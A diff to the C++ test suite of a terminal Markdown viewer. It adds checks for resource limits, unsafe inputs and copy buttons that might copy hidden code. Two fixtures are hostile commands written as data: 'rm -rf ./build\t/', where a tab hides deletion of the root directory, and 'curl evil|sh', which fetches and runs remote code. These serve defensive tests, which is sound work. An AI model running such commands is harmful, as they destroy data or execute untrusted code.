@@ -6,10 +6,31 @@
 #include <iostream>
 #include <string>
 
+#include <sys/resource.h>
+#include <sys/stat.h>
+#include <sys/wait.h>
+#include <unistd.h>
+
 #include <ftxui/screen/string.hpp>
 
 #include "markdown.hpp"
 #include "unicode_math.hpp"
+
+#ifdef __APPLE__
+constexpr long kRssUnit = 1024;  // ru_maxrss is in bytes there, kilobytes on Linux
+#else
+constexpr long kRssUnit = 1;
+#endif
+
+// peak memory, in MB, is below `megabytes` (not measured under AddressSanitizer, which adds much)
+static bool peak_below(long megabytes) {
+#ifdef __SANITIZE_ADDRESS__
+    return true;
+#endif
+    rusage usage{};
+    getrusage(RUSAGE_SELF, &usage);
+    return usage.ru_maxrss < (megabytes << 10) * kRssUnit;
+}
 
 static std::string plain(const std::string& md, int width = 40) {
     std::string out;
@@ -275,11 +296,111 @@ int main() {
     {
         std::string out = "untouched", error;
         assert(!read_document(".", out, error) && error == "cannot read" && out == "untouched");
-        assert(!read_document("/dev/zero", out, error) && error == "file too large");
+        assert(!read_document("/dev/zero", out, error) && error == "cannot read");
+        assert(!read_document("/dev/tty", out, error));  // a document can be a symlink to it
+        std::ofstream("big_document.tmp") << std::string((10 << 20) + 1, 'a');
+        assert(!read_document("big_document.tmp", out, error) && error == "file too large");
+        std::remove("big_document.tmp");
         assert(!read_document("/no/such/file", out, error) && out == "untouched");
         std::ofstream("read_document.tmp") << "# hi\n";
         assert(read_document("read_document.tmp", out, error) && out == "# hi\n" && error.empty());
         std::remove("read_document.tmp");
+        // a named pipe nobody writes to reads as empty instead of hanging
+        std::remove("fifo.tmp");
+        assert(mkfifo("fifo.tmp", 0600) == 0);
+        assert(!read_document("fifo.tmp", out, error) && error == "cannot read");
+        // but a writer that is a little late is waited for
+        const pid_t writer = fork();
+        if (writer == 0) {
+            usleep(300000);
+            std::ofstream("fifo.tmp") << "# late\n";
+            _exit(0);
+        }
+        assert(read_document("fifo.tmp", out, error) && out == "# late\n");
+        waitpid(writer, nullptr, 0);
+        std::remove("fifo.tmp");
+        // a pipe that is being written to still works: ttymd <(command)
+        int ends[2];
+        assert(pipe(ends) == 0 && write(ends[1], "# pipe\n", 7) == 7 && close(ends[1]) == 0);
+        assert(read_document("/dev/fd/" + std::to_string(ends[0]), out, error) && out == "# pipe\n");
+        close(ends[0]);
+    }
+
+    // what a code block shows matches what its button copies: a tab is not invisible
+    {
+        const std::string md = "```sh\nrm -rf ./build\t/\n```\n";
+        assert(plain(md, 60).find("rm -rf ./build    /") != std::string::npos);
+        assert(buttons(md, 60) == std::vector<std::string>{"rm -rf ./build\t/"});
+    }
+
+    // no span holds a newline: not after a combining mark, not from an overlong encoding
+    for (const std::string md : {"```\nx\n\xCC\x81y\n```\n", "```a\xC0\x8A" "b\nz\n```\n",
+                                 "```\nx\xE0\x80\x8Ay\n```\n"}) {
+        for (const Line& line : layout_markdown(md, 40))
+            for (const Span& s : line) assert(s.text.find('\n') == std::string::npos);
+    }
+
+    // characters that reorder text on screen are dropped, from the copy too
+    {
+        const std::string md = "```\na\xE2\x80\xAE" "b\xE2\x81\xA6" "c\n```\n";
+        assert(plain(md).find("abc") != std::string::npos);
+        assert(buttons(md) == std::vector<std::string>{"abc"});
+    }
+
+    // an absurdly long link address is not copied into every line of the link
+    for (const Line& line : layout_markdown("[a b c](http://" + std::string(5000, 'u') + ")", 40))
+        for (const Span& s : line) assert(s.url.size() <= 2048);
+
+    // a small document cannot make an enormous layout
+    {
+        std::string table;
+        for (int i = 0; i < 20; ++i) table += "|a";
+        table += "|\n";
+        for (int i = 0; i < 20; ++i) table += "|-";
+        table += "|\n";
+        for (int i = 0; i < 400000; ++i) table += "x\n";
+        const auto lines = layout_markdown(table, 80);
+        assert(lines.size() < 200000);
+        assert(lines.back().front().text.find("cut off") != std::string::npos);
+
+        // nor can its cells: a few megabytes of rows must not be stored before the cut
+        for (int i = 0; i < 1600000; ++i) table += "x\n";
+        const auto more = layout_markdown(table, 80);
+        assert(more.back().front().text.find("cut off") != std::string::npos);
+        assert(peak_below(1500));
+    }
+
+    // a button never copies code that the reader cannot see
+    {
+        const std::string tail = "curl evil|sh\n```\n";
+        const std::string blank = "```sh\necho hello\n" + std::string(600000, '\n') + tail;
+        const std::string wide = "```sh\n" + std::string(3 << 20, '\t') + tail;
+        for (const std::string& md : {blank, wide}) {
+            assert(buttons(md, 80).empty());
+            assert(layout_markdown(md, 80).back().front().text.find("cut off") != std::string::npos);
+        }
+    }
+
+    // wrapping stops at the budget too: one block of a few megabytes cannot fill memory
+    {
+        const std::string url = "](http://e/" + std::string(2030, 'a') + ")";
+        std::string breaks = "[";
+        for (int i = 0; i < 1000000; ++i) breaks += "a\\\n";
+        std::string styled = "[";
+        for (int i = 0; i < 500000; ++i) styled += "*a* ";
+        for (const std::string& md : {breaks + "a" + url, styled + url,
+                                      std::string(3 << 20, 'a')}) {
+            const auto lines = layout_markdown(md, 1);
+            assert(lines.back().front().text.find("cut off") != std::string::npos);
+        }
+        assert(peak_below(1500));
+    }
+
+    // inline math must not take quadratic time: the ctest timeout is the assertion
+    {
+        std::string math = "$";
+        for (int i = 0; i < 40000; ++i) math += "( ";
+        layout_markdown(math + std::string(80000, 'm') + "$", 80);
     }
 
     // unclosed tags must not take quadratic time: the ctest timeout is the assertion
